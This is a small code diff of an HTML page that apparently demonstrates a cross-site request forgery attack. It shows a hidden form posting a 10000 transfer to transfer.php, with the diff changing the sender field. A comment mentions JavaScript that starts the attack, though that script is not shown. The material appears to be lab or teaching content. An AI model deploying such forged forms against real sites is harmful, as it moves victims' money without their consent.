@@ -10,7 +10,7 @@
     <form action="transfer.php" method="post" style="display:none;" id="csrf-form">
         <input type="hidden" name="amount" value="10000">
         <input type="hidden" name="recipient" value="2">
-        <input type="hidden" name="sender" value="0">
+        <input type="hidden" name="sender" value="3">
     </form>
 
     <!-- A Javascript is Created to initiate the attack-->
